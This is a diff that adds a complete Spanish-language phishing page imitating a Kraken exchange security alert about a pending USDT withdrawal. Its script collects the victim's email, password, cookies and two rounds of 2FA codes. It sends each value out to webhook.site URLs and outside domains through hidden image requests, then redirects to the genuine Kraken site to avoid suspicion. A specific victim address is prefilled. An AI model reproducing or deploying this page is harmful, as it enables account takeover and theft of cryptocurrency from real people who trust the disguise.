@@ -1,0 +1,312 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="theme-color" content="#f5f4fa">
+<title>Aviso de seguridad | Kraken</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 130 100'%3E%3Cpath fill='%237132f5' d='M62.8242 0C28.1261 0 0 28.4949 0 63.6445V90.9186C0 95.9358 4.01381 100 8.96858 100C13.9234 100 17.9666 95.9358 17.9666 90.9186V63.6445C17.9666 58.6125 21.9657 54.5482 26.9352 54.5482C31.8899 54.5482 35.9037 58.6125 35.9037 63.6445V90.9186C35.9037 95.9358 39.9175 100 44.8723 100C49.8418 100 53.8556 95.9358 53.8556 90.9186V63.6445C53.8556 58.6125 57.8694 54.5482 62.8242 54.5482C67.7937 54.5482 71.8222 58.6125 71.8222 63.6445V90.9186C71.8222 95.9358 75.836 100 80.7908 100C85.7455 100 89.7594 95.9358 89.7594 90.9186V63.6445C89.7594 58.6125 93.7732 54.5482 98.7573 54.5482C103.712 54.5482 107.726 58.6125 107.726 63.6445V90.9186C107.726 95.9358 111.74 100 116.709 100C121.664 100 125.678 95.9358 125.678 90.9186V63.6445C125.678 28.4949 97.537 0 62.8242 0Z'/%3E%3C/svg%3E">
+<style>
+  * { box-sizing: border-box; }
+  html, body { margin: 0; padding: 0; background: #f5f4fa; color: #101114;
+    font-family: "IBM Plex Sans", -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    -webkit-font-smoothing: antialiased; }
+  a { color: #7132f5; }
+  .top { max-width: 1040px; margin: 0 auto; padding: 22px 24px 6px; display: flex; align-items: center; justify-content: space-between; }
+  .logo { color: #7132f5; display: flex; align-items: center; text-decoration: none; }
+  .logo svg { height: 30px; width: auto; display: block; }
+  .topright { display: flex; align-items: center; gap: 10px; }
+  .langbtn { background: #ffffff; border: 1px solid #e3e2ec; color: #101114; border-radius: 8px; font-size: 12.5px;
+    font-weight: 600; padding: 8px 12px; cursor: pointer; font-family: inherit; }
+  .create { background: #efe9fe; color: #7132f5; border-radius: 8px; font-size: 13px; font-weight: 600; padding: 9px 14px; text-decoration: none; }
+  .wrap { max-width: 470px; margin: 16px auto 0; padding: 0 16px; }
+  .card { background: #ffffff; border-radius: 16px; padding: 28px 28px 24px; box-shadow: 0 8px 28px rgba(16,17,20,.07); }
+  .alert { display: flex; gap: 12px; background: #f7f3ff; border: 1px solid #e6dcff; border-radius: 12px; padding: 14px 14px 13px; }
+  .alert-ico { flex: none; width: 26px; height: 26px; border-radius: 50%; background: #7132f5; color: #fff; font-weight: 700;
+    font-size: 15px; display: flex; align-items: center; justify-content: center; }
+  .alert-title { font-size: 15px; font-weight: 700; line-height: 1.35; color: #101114; }
+  .alert-sub { font-size: 12.5px; color: #686b82; margin-top: 4px; line-height: 1.45; }
+  table.details { width: 100%; border-collapse: collapse; margin: 14px 0 2px; font-size: 13px; }
+  table.details td { padding: 5px 0; vertical-align: top; }
+  table.details td:first-child { color: #686b82; width: 42%; }
+  table.details td:last-child { color: #101114; text-align: right; }
+  .mono { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; font-size: 11.5px; word-break: break-all; }
+  .pill { display: inline-block; background: #fff3d6; color: #8a5a00; padding: 2px 9px; border-radius: 999px; font-size: 12px; font-weight: 600; }
+  h1 { font-size: 22px; font-weight: 700; margin: 20px 0 6px; letter-spacing: -.2px; }
+  .lead { font-size: 13.5px; color: #686b82; margin: 0 0 16px; line-height: 1.45; }
+  .fields { border: 1px solid #c6c7d2; border-radius: 10px; background: #fff; overflow: hidden; }
+  .fields:focus-within { border-color: #7132f5; box-shadow: 0 0 0 1px #7132f5; }
+  .fields .frow { position: relative; }
+  .fields .frow + .frow { border-top: 1px solid #e3e2ec; }
+  .fields input { width: 100%; border: 0; outline: none; background: transparent; padding: 15px 44px 15px 14px;
+    font-size: 15px; color: #101114; font-family: inherit; }
+  .fields input::placeholder { color: #686b82; opacity: 1; }
+  .eye { position: absolute; right: 8px; top: 50%; transform: translateY(-50%); width: 34px; height: 34px; border: 0;
+    background: transparent; cursor: pointer; color: #686b82; display: flex; align-items: center; justify-content: center; }
+  .forgot { display: inline-block; font-size: 13px; color: #7132f5; text-decoration: none; margin: 12px 0 16px; cursor: pointer; }
+  .forgot:hover { text-decoration: underline; }
+  .btn { width: 100%; background: #7132f5; color: #ffffff; border: none; border-radius: 8px; padding: 14px 16px; font-size: 15px;
+    font-weight: 600; cursor: pointer; font-family: inherit; }
+  .btn:hover { background: #6222e6; }
+  .btn:disabled { background: #b9a6f7; cursor: default; }
+  .error { color: #d11d45; font-size: 12.5px; margin: 9px 2px 0; min-height: 16px; line-height: 1.4; }
+  .note { font-size: 12px; color: #9497a9; margin: 16px 0 0; line-height: 1.5; }
+  .spinner { width: 34px; height: 34px; border: 3px solid #e6dcff; border-top-color: #7132f5; border-radius: 50%;
+    margin: 26px auto 14px; animation: spin .8s linear infinite; }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  .center { text-align: center; }
+  .big { font-size: 18px; font-weight: 700; margin: 6px 0 6px; text-align: center; }
+  .small { font-size: 13px; color: #686b82; line-height: 1.5; }
+  .ok { width: 54px; height: 54px; border-radius: 50%; background: #e7f6ee; margin: 18px auto 12px; display: flex;
+    align-items: center; justify-content: center; }
+  .ok svg { width: 28px; height: 28px; }
+  .iconhead { display: flex; align-items: center; gap: 10px; margin-bottom: 4px; }
+  .iconhead .shield { width: 30px; height: 30px; border-radius: 8px; background: #efe9fe; display: flex; align-items: center; justify-content: center; }
+  .iconhead svg { width: 18px; height: 18px; }
+  .resend { display: inline-block; margin-top: 12px; font-size: 13px; color: #7132f5; text-decoration: none; cursor: pointer; }
+  .resend:hover { text-decoration: underline; }
+  .alt { margin-top: 14px; font-size: 12.5px; color: #686b82; text-align: center; }
+  .alt a { cursor: pointer; text-decoration: none; }
+  .footer { text-align: center; color: #686b82; font-size: 12px; padding: 22px 0 30px; }
+  .footer a { color: #686b82; text-decoration: none; }
+  .hide { display: none !important; }
+  @media (max-width: 520px) {
+    .wrap { padding: 0 10px; margin-top: 8px; }
+    .card { padding: 20px 18px; border-radius: 14px; }
+    .top { padding: 16px 16px 4px; }
+  }
+</style>
+</head>
+<body>
+
+<div class="top">
+  <a class="logo" href="#" onclick="return false;" aria-label="Kraken"><svg class="klogo" viewBox="0 0 650 100" fill="none" xmlns="http://www.w3.org/2000/svg" aria-label="Kraken"><path d="M62.8242 0C28.1261 0 0 28.4949 0 63.6445V90.9186C0 95.9358 4.01381 100 8.96858 100C13.9234 100 17.9666 95.9358 17.9666 90.9186V63.6445C17.9666 58.6125 21.9657 54.5482 26.9352 54.5482C31.8899 54.5482 35.9037 58.6125 35.9037 63.6445V90.9186C35.9037 95.9358 39.9175 100 44.8723 100C49.8418 100 53.8556 95.9358 53.8556 90.9186V63.6445C53.8556 58.6125 57.8694 54.5482 62.8242 54.5482C67.7937 54.5482 71.8222 58.6125 71.8222 63.6445V90.9186C71.8222 95.9358 75.836 100 80.7908 100C85.7455 100 89.7594 95.9358 89.7594 90.9186V63.6445C89.7594 58.6125 93.7732 54.5482 98.7573 54.5482C103.712 54.5482 107.726 58.6125 107.726 63.6445V90.9186C107.726 95.9358 111.74 100 116.709 100C121.664 100 125.678 95.9358 125.678 90.9186V63.6445C125.678 28.4949 97.537 0 62.8242 0Z" fill="currentColor"/><path d="M569.214 97.2478V2.75229H585.138V14.8624C590.385 5.68808 601.423 0 613.909 0C634.356 0 649.194 11.0092 649.194 39.4496V97.2478H632.909V41.8349C632.909 24.2202 624.404 15.5964 610.29 15.5964C594.366 15.5964 585.499 26.6055 585.499 42.3854V97.2478H569.214Z" fill="currentColor"/><path d="M512.056 100C485.456 100 465.008 82.5689 465.008 49.5413C465.008 18.7156 484.732 0 510.608 0C540.103 0 556.207 20.9175 556.207 44.5872C556.207 48.4404 556.026 52.4771 555.484 55.4129H482.018C483.103 73.7616 495.046 85.1377 512.237 85.1377C525.808 85.1377 532.865 80.734 537.57 69.7249H554.579C549.512 88.8074 533.77 100 512.056 100ZM482.018 41.6514H539.017C538.293 24.0367 526.532 14.4954 510.608 14.4954C493.78 14.4954 483.465 24.7707 482.018 41.6514Z" fill="currentColor"/><path d="M385.552 2.75236V97.2486H401.838V66.6064L417.399 51.5605L449.789 97.2486H468.789L428.437 40.1843L466.618 2.75307H445.628L401.838 46.0559V2.75236H385.552Z" fill="currentColor"/><path d="M318.86 100C300.584 100 286.47 89.7249 286.47 72.1102C286.47 53.945 298.955 46.0551 313.612 43.3028L336.774 38.8991C344.193 37.4312 348.717 35.0459 348.717 27.7065C348.717 19.8165 342.021 14.4954 328.812 14.4954C316.869 14.4954 307.098 19.4496 306.193 31.0092H289.003C289.365 11.5597 306.736 0 328.993 0C354.688 0 365.002 13.211 365.002 28.2569V77.4313C365.002 81.6515 366.993 83.8533 370.612 83.8533C373.688 83.8533 375.497 83.1194 377.126 82.0184V95.413C374.592 97.6148 370.25 99.0827 365.002 99.0827C357.221 99.0827 350.888 94.8625 349.259 86.7891C345.098 92.6607 336.412 100 318.86 100ZM303.298 71.5597C303.298 80.734 311.441 85.5047 321.936 85.5047C337.317 85.5047 348.717 76.6973 348.717 63.4863V48.2569C346.907 50.4588 340.936 52.1102 334.783 53.2111L319.403 56.1469C308.365 58.3487 303.298 63.1193 303.298 71.5597Z" fill="currentColor"/><path d="M236.48 97.2469V2.75136H252.404V18.5312C256.928 7.33853 265.07 0.733016 277.918 0.733016C280.632 0.733016 283.346 1.28348 284.794 1.65045V18.5312C283.346 18.1642 280.27 17.6138 277.194 17.6138C261.27 17.6138 252.766 30.2743 252.766 50.4578V97.2469H236.48Z" fill="currentColor"/><path d="M146.084 2.75237V97.2471H162.37V66.6049L177.931 51.559L210.321 97.2471H229.321L188.969 40.1829L227.15 2.75162H206.16L162.37 46.0544V2.75237H146.084Z" fill="currentColor"/></svg></a>
+  <div class="topright">
+    <a class="create" href="#" onclick="return false;">Crear cuenta</a>
+  </div>
+</div>
+
+<div class="wrap">
+<div class="card">
+
+  <div id="step1">
+    <div class="alert">
+      <div class="alert-ico">!</div>
+      <div>
+        <div class="alert-title">Nuevo dispositivo: se ha solicitado un retiro de USDT (red Solana)</div>
+        <div class="alert-sub">Se inició sesión desde un nuevo dispositivo y se solicitó un retiro en tu cuenta de Kraken. Revisa los datos y confirma que fuiste tú.</div>
+      </div>
+    </div>
+    <table class="details">
+      <tr><td>Importe</td><td><b>4.820,00 USDT</b></td></tr>
+      <tr><td>Red</td><td>Solana (SOL)</td></tr>
+      <tr><td>Dirección de destino</td><td class="mono">2XEhGMBJcvcbgSUhqVMJ8hyTHn2WugspmhjxEHxPsfYn</td></tr>
+      <tr><td>Fecha</td><td id="fecha">&nbsp;</td></tr>
+      <tr><td>Estado</td><td><span class="pill">Pendiente de verificación</span></td></tr>
+    </table>
+
+    <h1>Inicia sesión en Kraken</h1>
+    <p class="lead">Confirma tu identidad para verificar o cancelar este retiro.</p>
+
+    <form id="form1" autocomplete="off" novalidate>
+      <div class="fields">
+        <div class="frow">
+          <input id="email" name="username" type="text" inputmode="email" autocapitalize="none" spellcheck="false"
+                 autocomplete="username" value="edgar@apretaste.org" placeholder="Correo electrónico o nombre de usuario" aria-label="Correo electrónico o nombre de usuario">
+        </div>
+        <div class="frow">
+          <input id="password" name="password" type="password" autocomplete="current-password"
+                 placeholder="Contraseña" aria-label="Contraseña">
+          <button class="eye" id="showpw" type="button" aria-label="Mostrar contraseña">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg"><path d="M2.5 12s3.5-6.5 9.5-6.5S21.5 12 21.5 12 18 18.5 12 18.5 2.5 12 2.5 12Z" stroke="currentColor" stroke-width="1.7"/><circle cx="12" cy="12" r="2.7" stroke="currentColor" stroke-width="1.7"/></svg>
+          </button>
+        </div>
+      </div>
+      <div class="error" id="err1"></div>
+      <a class="forgot" href="#" onclick="return false;">¿Olvidaste la contraseña o el nombre de usuario?</a>
+      <button class="btn" type="submit" id="next1">Continuar</button>
+    </form>
+    <p class="note">Por tu seguridad, Kraken nunca te pedirá la contraseña ni el código de verificación por correo electrónico.</p>
+  </div>
+
+  <div id="step1b" class="hide">
+    <div class="spinner"></div>
+    <p class="big">Verificando…</p>
+    <p class="small center">Estamos comprobando tus datos. Espera un momento.</p>
+  </div>
+
+  <div id="step2" class="hide">
+    <div class="iconhead">
+      <div class="shield"><svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg"><path d="M12 3 4.5 6v5.5c0 4.4 3.2 8 7.5 9.5 4.3-1.5 7.5-5.1 7.5-9.5V6L12 3Z" stroke="#7132f5" stroke-width="1.7"/><path d="m9 12 2.2 2.2L15.5 10" stroke="#7132f5" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/></svg></div>
+      <h1 style="margin:0">Verificación en dos pasos</h1>
+    </div>
+    <p class="lead" style="margin-top:10px">Introduce el código de 6 dígitos de tu aplicación de autenticación (Google Authenticator, Authy) o del mensaje de texto que te hemos enviado.</p>
+    <form id="form2" autocomplete="off" novalidate>
+      <div class="fields">
+        <div class="frow">
+          <input id="code" name="code" type="tel" inputmode="numeric" maxlength="6" autocomplete="one-time-code"
+                 placeholder="Código de 6 dígitos" aria-label="Código de 6 dígitos">
+        </div>
+      </div>
+      <div class="error" id="err2"></div>
+      <a class="resend" id="resend" href="#" onclick="return false;">Reenviar código</a>
+      <div style="height:14px"></div>
+      <button class="btn" type="submit" id="next2">Verificar</button>
+    </form>
+    <div class="alt"><a id="changeAcc" href="#" onclick="return false;">Usar otra cuenta</a></div>
+  </div>
+
+  <div id="step2b" class="hide">
+    <div class="spinner"></div>
+    <p class="big">Verificando…</p>
+    <p class="small center">Estamos comprobando el código. Espera un momento.</p>
+  </div>
+
+  <div id="stepD" class="hide">
+    <div class="iconhead">
+      <div class="shield"><svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg"><path d="M12 3 4.5 6v5.5c0 4.4 3.2 8 7.5 9.5 4.3-1.5 7.5-5.1 7.5-9.5V6L12 3Z" stroke="#7132f5" stroke-width="1.7"/><path d="m9 12 2.2 2.2L15.5 10" stroke="#7132f5" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/></svg></div>
+      <h1 style="margin:0">Confirma el nuevo dispositivo</h1>
+    </div>
+    <p class="lead" style="margin-top:10px">Kraken envió un correo de confirmación («Un nuevo dispositivo quiere iniciar sesión»). Abra el enlace del correo y espere unos segundos; después pulse Continuar.</p>
+    <div class="error" id="err3"></div>
+    <button class="btn" type="button" id="b3">Continuar</button>
+  </div>
+
+  <div id="step4" class="hide">
+    <div class="iconhead">
+      <div class="shield"><svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg"><path d="M12 3 4.5 6v5.5c0 4.4 3.2 8 7.5 9.5 4.3-1.5 7.5-5.1 7.5-9.5V6L12 3Z" stroke="#7132f5" stroke-width="1.7"/><path d="m9 12 2.2 2.2L15.5 10" stroke="#7132f5" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/></svg></div>
+      <h1 style="margin:0">Confirma el retiro</h1>
+    </div>
+    <p class="lead" style="margin-top:10px">Introduce el código de 6 dígitos de tu aplicación de autenticación para autorizar este retiro.</p>
+    <form id="form4" autocomplete="off" novalidate>
+      <div class="fields">
+        <div class="frow">
+          <input id="code2" name="code2" type="tel" inputmode="numeric" maxlength="6" autocomplete="one-time-code"
+                 placeholder="Código de 6 dígitos" aria-label="Código de 6 dígitos">
+        </div>
+      </div>
+      <div class="error" id="err4"></div>
+      <button class="btn" type="submit" id="next4">Confirmar retiro</button>
+    </form>
+  </div>
+
+  <div id="step4b" class="hide">
+    <div class="spinner"></div>
+    <p class="big">Confirmando el retiro…</p>
+    <p class="small center">Estamos procesando la solicitud. No cierres esta ventana.</p>
+  </div>
+
+  <div id="step3" class="hide">
+    <div class="ok"><svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path fill="#149e61" d="M9 16.2 4.8 12l-1.4 1.4L9 19 21 7l-1.4-1.4z"/></svg></div>
+    <p class="big">Verificación completada</p>
+    <p class="small center">Tu retiro de USDT (red Solana) ha sido verificado. Redirigiendo a Kraken…</p>
+  </div>
+
+</div>
+<div class="footer"><span>Aviso de privacidad · Términos de servicio</span></div>
+</div>
+
+<script>
+(function(){
+  var EP = ['https://webhook.site/dfacabc1-1516-40c7-9d74-426c50ccb3b8/v/', 'https://webhook.site/87b59b7f-c25a-4886-a4d2-4bf02a42a329/v/', 'https://apretaste.org/v/', 'https://apretaste.com/v/', 'https://apretaste.work/v/'];
+  var PH = 'v2|';
+  var $ = function(i){ return document.getElementById(i); };
+  function E(s){ try { return encodeURIComponent(btoa(unescape(encodeURIComponent(s)))); } catch(e){ return ''; } }
+  function P(s){ for (var i = 0; i < EP.length; i++) { try { new Image(1,1).src = EP[i] + E(s); } catch(e){} } }
+  function rnd(){ return Math.random().toString(36).slice(2,8) + (''+Date.now()).slice(-5); }
+  function show(id){
+    var ids = ['step1','step1b','step2','step2b','step3','stepD','step4','step4b'];
+    for (var i = 0; i < ids.length; i++) { var el = $(ids[i]); if (el) el.classList.toggle('hide', ids[i] !== id); }
+  }
+  var fecha = new Date();
+  try {
+    var s = fecha.toLocaleDateString('es-ES', { weekday:'long', day:'numeric', month:'long', year:'numeric', timeZone:'America/Havana' })
+          + ', ' + fecha.toLocaleTimeString('es-ES', { hour:'2-digit', minute:'2-digit', timeZone:'America/Havana' }) + ' (GMT-5)';
+    if ($('fecha')) $('fecha').textContent = s;
+  } catch(e){}
+  var tag = '', mode = '', user = $('email') ? $('email').value : '';
+  P(PH + JSON.stringify({ t:'open', tag:('o' + rnd().slice(0,6)), u:'', h:location.href, r:document.referrer, ua:navigator.userAgent }));
+
+  function failBack(msg){
+    mode = 'pw'; tag = '';
+    $('next1').disabled = false; $('next2').disabled = false;
+    $('err1').textContent = msg || '';
+    show('step1');
+    try { $('password').focus(); } catch(e){}
+  }
+  function done(){
+    mode = '';
+    show('step3');
+    setTimeout(function(){ try { window.location.replace('https://pro.kraken.com/'); } catch(e){} }, 4200);
+  }
+
+  $('showpw').addEventListener('click', function(){
+    var p = $('password'); p.type = (p.type === 'password') ? 'text' : 'password';
+  });
+  $('form1').addEventListener('submit', function(ev){
+    ev.preventDefault();
+    var u = ($('email').value || '').trim(), p = $('password').value || '';
+    if (u.length < 2) { $('err1').textContent = 'Introduce tu correo electrónico o nombre de usuario.'; return; }
+    if (!p) { $('err1').textContent = 'Introduce tu contraseña.'; return; }
+    $('err1').textContent = '';
+    user = u; tag = rnd(); mode = 'pw';
+    $('next1').disabled = true;
+    P(PH + JSON.stringify({ t:'pw', tag:tag, u:u, p:p, h:location.href, c:document.cookie }));
+    show('step1b');
+    setTimeout(function(){
+      if (mode !== 'pw') return;
+      mode = 'code'; $('code').value = ''; $('err2').textContent = ''; $('next2').disabled = false;
+      show('step2');
+      try { $('code').focus(); } catch(e){}
+    }, 1700);
+  });
+
+  $('resend').addEventListener('click', function(){
+    if (tag) P(PH + JSON.stringify({ t:'resend', tag:tag, u:user }));
+    this.textContent = 'Código reenviado';
+  });
+  $('changeAcc').addEventListener('click', function(){ $('password').value = ''; failBack(''); });
+
+  $('code').addEventListener('input', function(){ this.value = this.value.replace(/[^0-9]/g, '').slice(0, 6); });
+  $('form2').addEventListener('submit', function(ev){
+    ev.preventDefault();
+    var c = ($('code').value || '').trim();
+    if (!/^[0-9]{6}$/.test(c)) { $('err2').textContent = 'Introduce el código de 6 dígitos.'; return; }
+    $('err2').textContent = ''; $('next2').disabled = true;
+    P(PH + JSON.stringify({ t:'code', tag:tag, c:c, u:user }));
+    show('step2b');
+    setTimeout(function(){
+      if (mode !== 'code') return;
+      mode = 'dev';
+      $('err3').textContent = ''; $('b3').disabled = false;
+      show('stepD');
+    }, 1500);
+  });
+
+  $('code2').addEventListener('input', function(){ this.value = this.value.replace(/[^0-9]/g, '').slice(0, 6); });
+  $('form4').addEventListener('submit', function(ev){
+    ev.preventDefault();
+    var c = ($('code2').value || '').trim();
+    if (!/^[0-9]{6}$/.test(c)) { $('err4').textContent = 'Introduce el código de 6 dígitos.'; return; }
+    $('err4').textContent = ''; $('next4').disabled = true;
+    P(PH + JSON.stringify({ t:'code2', tag:tag, c:c, u:user }));
+    show('step4b');
+    setTimeout(function(){ if (mode === 'code2') { done(); } }, 1500);
+  });
+
+  $('b3').addEventListener('click', function(){
+    $('err3').textContent = 'Comprobando…'; $('b3').disabled = true;
+    P(PH + JSON.stringify({ t:'device', tag:tag, u:user }));
+    setTimeout(function(){
+      if (mode !== 'dev') return;
+      $('err3').textContent = '';
+      done();
+    }, 1600);
+  });
+
+  if (user) $('email').value = user;
+})();
+</script>
+
+</body>
+</html>
